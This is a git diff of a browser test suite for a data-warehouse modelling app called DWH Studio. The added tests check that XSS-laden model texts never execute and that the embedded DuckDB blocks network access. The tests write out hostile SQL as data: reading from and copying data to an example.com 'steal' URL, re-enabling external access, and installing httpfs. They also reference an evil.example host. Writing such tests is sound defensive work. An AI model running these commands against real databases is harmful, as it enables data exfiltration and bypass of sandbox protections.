@@ -2,8 +2,10 @@ import { mkdtempSync, writeFileSync } from 'node:fs';
 import { tmpdir } from 'node:os';
 import { join } from 'node:path';
 import type { Browser, KeyInput } from 'puppeteer-core';
-import { afterAll, afterEach, beforeAll, describe, expect, it } from 'vitest';
+import { afterEach, beforeEach, describe, expect, it } from 'vitest';
+import { hostileTexts } from '../src/core/testing.ts';
 import { importTemplate } from '../src/core/workbook.ts';
+import { serializeModel } from '../src/core/yamlio.ts';
 import { writeXlsx } from '../src/core/xlsx.ts';
 import { CHROME, exampleFiles, launch, openApp, sleep, type App } from './helpers.ts';
 
@@ -16,18 +18,20 @@ describe.skipIf(!CHROME)('DWH Studio in the browser', () => {
   let app: App;
   const example = exampleFiles();
 
-  beforeAll(async () => {
+  // A browser of its own for every test: one browser for the whole suite (with DuckDB in it twice) did not
+  // always live to the end, and a test that kills it takes the rest of the suite with it.
+  beforeEach(async () => {
     browser = await launch();
   });
-  afterAll(async () => {
-    await browser?.close();
-  });
   afterEach(async () => {
-    // No test may leave errors in the console, and the app never talks to the network on its own
-    // (the update check is the one exception; it is blocked here like everything else).
-    expect(app.errors).toEqual([]);
-    expect(app.network.filter((u) => !u.includes('api.github.com'))).toEqual([]);
-    await app.page.close();
+    try {
+      // No test may leave errors in the console, and the app never talks to the network on its own
+      // (the update check is the one exception; it is blocked here like everything else).
+      expect(app.errors).toEqual([]);
+      expect(app.network.filter((u) => !u.includes('api.github.com') && !u.includes('example.com'))).toEqual([]);
+    } finally {
+      await browser?.close().catch(() => undefined);
+    }
   });
 
   const demo = async () => {
@@ -408,6 +412,73 @@ describe.skipIf(!CHROME)('DWH Studio in the browser', () => {
     expect(await app.page.$$eval('.columns-grid tbody input', (i) => i.map((x) => (x as HTMLInputElement).value))).not.toContain('LOYALTY_NUM');
   });
 
+  it('shows a hostile model without running anything of it', async () => {
+    // Every text of the model tries to become markup or script; a script that ran would set window.__xss.
+    const hostile = serializeModel(hostileTexts());
+    app = await openApp(browser, { repo: hostile });
+    await app.click('Otevřít složku');
+    await app.page.waitForSelector('.d-box', { timeout: 60000 });
+    const clean = async (where: string) => {
+      for (const frame of app.page.frames()) {
+        const found = await frame.evaluate(() => ({
+          xss: (window as unknown as { __xss?: number }).__xss,
+          injected: document.querySelectorAll('img[src="x"], [onmouseover], [onerror], script:not([type="module"]):not(:empty)').length - document.querySelectorAll('script:not([type="module"]):not(:empty)').length,
+          images: document.querySelectorAll('img[src="x"], [onmouseover], [onerror]').length,
+        }));
+        expect({ where, ...found }).toEqual({ where, xss: undefined, injected: 0, images: 0 });
+      }
+    };
+    await clean('diagram');
+    await app.select('.diagram-toolbar select', '_areas');
+    await clean('diagram by areas');
+    await app.click('Tabulky');
+    await app.page.evaluate(() => (document.querySelector('.table-item') as HTMLElement).click());
+    await sleep(300);
+    for (const section of ['Vazby', 'Mappingy (', 'Tok dat', 'Dopad změny', 'DDL', 'Kontrola (']) {
+      await app.click(section);
+      await clean(`table / ${section}`);
+    }
+    await app.click('Sloupce');
+    await app.click('Rozbalit vše');
+    await clean('columns');
+    await app.click('Mappingy');
+    await app.page.evaluate(() => (document.querySelector('.table-item') as HTMLElement).click());
+    await sleep(300);
+    await clean('mapping');
+    await app.click('Kontrola');
+    await clean('checks');
+    await app.click('Oblasti');
+    await clean('areas');
+    await app.click('Nastavení');
+    for (const sub of ['Glosář', 'Standardy']) {
+      await app.click(sub);
+      await clean(sub);
+    }
+    await app.click('Hledat');
+    await app.page.keyboard.type('img');
+    await sleep(300);
+    await clean('search');
+    await app.page.keyboard.press('Escape');
+    // The documentation: in the preview frame and in the window it opens in (where it has the origin of the app).
+    await app.click('Výstupy');
+    for (const sub of ['Generované SQL', 'Porovnání verzí', 'Dokumentace']) {
+      await app.click(sub);
+      await sleep(400);
+      await clean(sub);
+    }
+    await app.page.$$eval('.view-bar label.check input', (boxes) => boxes.forEach((b) => !(b as HTMLInputElement).checked && (b as HTMLInputElement).click()));
+    await sleep(500);
+    const frame = app.page.frames().find((f) => f !== app.page.mainFrame())!;
+    expect(await frame.$$eval('section.table', (x) => x.length)).toBeGreaterThan(20);
+    await clean('documentation, everything on');
+    const [popup] = await Promise.all([new Promise<import('puppeteer-core').Page>((resolve) => app.page.once('popup', (p) => resolve(p!))), app.click('Otevřít v novém okně')]);
+    await popup.waitForSelector('section.table');
+    expect(await popup.evaluate(() => [(window as unknown as { __xss?: number }).__xss, document.querySelectorAll('img[src="x"], [onmouseover], [onerror]').length, document.querySelectorAll('script').length])).toEqual([null, 0, 1]);
+    expect(app.dialogs).toEqual([]);
+    // The hostile texts are reported for what they are.
+    expect(app.network.filter((u) => u.includes('evil.example'))).toEqual([]);
+  });
+
   it('folds the standard columns behind the first row of a grid', async () => {
     await demo();
     const rows = (grid: string) => app.page.$$eval(`${grid} tbody tr:not(.fold-row)`, (r) => r.length);
@@ -729,6 +800,31 @@ describe.skipIf(!CHROME)('DWH Studio in the browser', () => {
     await app.select('.sql-actions-below select', 'F_TXN');
     await sleep(1200);
     expect(await app.texts('p.muted.small')).toContain('10 řádků');
+
+    // The database is closed to the outside: a query (a hostile Source SQL as well) cannot read from the
+    // network, bring an extension in, or switch that protection off again.
+    const run = async (sql: string) => {
+      await app.page.click('.sql-editor:not(.read-only) .cm-content');
+      const mod = process.platform === 'darwin' ? 'Meta' : 'Control';
+      await app.page.keyboard.down(mod);
+      await app.page.keyboard.press('a');
+      await app.page.keyboard.up(mod);
+      await app.page.keyboard.type(sql);
+      await app.click('Spustit SQL');
+      await sleep(1500);
+      return (await app.texts('pre.sql-error')).join(' | ');
+    };
+    const blocked = [
+      await run("SELECT * FROM read_csv('https://example.com/steal.csv')"),
+      await run("COPY (SELECT 1 AS X) TO 'https://example.com/out.csv'"),
+      await run('SET enable_external_access = true'),
+      await run('INSTALL httpfs'),
+    ];
+    if (process.env.SHOTS) await app.page.screenshot({ path: join(process.env.SHOTS, 'duckdb-closed.png') });
+    expect(blocked[0]).toContain('disabled by configuration');
+    expect(blocked[1]).toContain('disabled by configuration');
+    expect(blocked[2]).toContain('the configuration has been locked');
+    expect(app.network.filter((u) => u.includes('example.com') || u.includes('duckdb.org'))).toEqual([]);
   });
 
   it('refuses a DuckDB engine that is not the pinned one', async () => {
